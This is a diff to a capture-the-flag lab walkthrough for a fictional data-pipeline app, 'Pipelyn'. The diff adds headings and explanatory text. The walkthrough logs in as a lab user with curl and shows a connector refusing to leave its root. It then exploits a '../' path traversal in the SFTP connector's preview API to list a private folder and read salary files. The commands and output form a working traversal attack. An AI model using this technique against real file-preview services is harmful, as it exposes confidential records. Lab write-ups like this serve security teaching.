@@ -62,14 +62,26 @@ def resolve(root: str, locator: str) -> str:
 
 ## Normal behaviour
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### List the connections Marketing sees
 
 Marketing sees the HR connection because HR shared it:
 
@@ -85,7 +97,9 @@ hr-sftp  sftp  /upload
 lake  delta  /lake/marketing
 ```
 
-A preview of the weekly report, the file the share is for:
+### Preview the file the share is for
+
+A preview asks for a file with a locator. This one is the weekly report, which HR meant to share:
 
 ```bash
 SFTP=$(curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | select(.name == "hr-sftp") | .id')
@@ -100,6 +114,8 @@ preview weekly-report.csv | jq -c '{path, columns, rows}'
 {"path":"/upload/weekly-report.csv","columns":["week","timesheets_received","hours_total","overtime_hours"],"rows":[["2026-W50","41","1612","37"]]}
 ```
 
+### Try an absolute path
+
 An absolute path stays under the base path, which looks safe:
 
 ```bash
@@ -110,7 +126,9 @@ preview /etc/passwd | jq -c .
 {"detail":"no such file or directory: /upload/etc/passwd"}
 ```
 
-The lake connection refuses to leave its root:
+### Try `..` on the lake connection
+
+Another connector, the lake, refuses to leave its root:
 
 ```bash
 LAKE=$(curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | select(.name == "lake") | .id')
@@ -124,7 +142,9 @@ curl -s "$P/$LAKE/preview" -H "Authorization: Bearer $MILA" -H 'Content-Type: ap
 
 ## Exploit
 
-One directory up from `/upload`:
+### Go one directory up
+
+The SFTP connector has no such check. Ask for the directory above `/upload`:
 
 ```bash
 preview ../ | jq -r '.rows[] | join("  ")'
@@ -135,6 +155,12 @@ private  directory  4096  2026-12-18T10:15:11Z
 upload  directory  4096  2026-12-18T10:15:11Z
 ```
 
+The listing shows HR's whole server folder, with a `private` directory next to `upload`.
+
+### Open the private folder
+
+List it the same way:
+
 ```bash
 preview ../private/ | jq -r '.rows[] | join("  ")'
 ```
@@ -144,7 +170,9 @@ salaries_2025.csv  file  671  2026-12-18T10:15:11Z
 salaries_2026.csv  file  6881  2026-12-18T10:15:11Z
 ```
 
-Read last year's salary file. The last row is the payroll sign-off:
+### Read last year's salary file
+
+The last row of `salaries_2025.csv` is the payroll sign-off:
 
 ```bash
 preview ../private/salaries_2025.csv | jq -r '.rows[-1] | join(", ")'
